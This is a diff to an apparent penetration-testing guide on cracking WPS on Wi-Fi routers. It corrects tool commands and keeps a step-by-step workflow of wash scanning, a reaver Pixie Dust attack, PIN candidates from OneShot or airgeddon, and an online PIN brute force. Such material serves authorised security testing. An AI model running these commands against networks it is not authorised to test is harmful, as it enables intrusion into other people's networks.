@@ -119,7 +119,8 @@ Attack viability:
 
 ```bash
 # Trigger PBC pairing attempt
-sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -p '00000000' -P
+# reaver's -P is the pixiedust loop, not push-button. PBC uses wpa_supplicant on a managed interface:
+sudo wpa_cli -i wlan0 wps_pbc any
 ```
 
 ## PIN-Default Patterns
@@ -128,7 +129,8 @@ Some vendors derive the WPS PIN from MAC + serial. With known algorithms:
 
 ```bash
 # wpscalc / WPSPIN — calculate likely PINs from BSSID
-wpspin --bssid AA:BB:CC:DD:EE:FF
+# (a standalone `wpspin --bssid` tool is UNVERIFIED) Use OneShot's built-in PIN generators
+# or airgeddon's known-PIN database instead.
 # Outputs candidate PINs to try first before brute
 ```
 
@@ -158,7 +160,7 @@ sudo wash -i wlan0mon
 sudo reaver -i wlan0mon -b <BSSID> -K 1 -vvv
 
 # 4. If Pixie Dust fails, try vendor-specific PIN candidates
-wpspin --bssid <BSSID> | head -10
+# candidate PINs: OneShot's PIN generators or airgeddon's known-PIN database
 
 # 5. Online brute as last resort
 sudo reaver -i wlan0mon -b <BSSID> -L -N -d 15 -t 30 -r 3:30 -vv
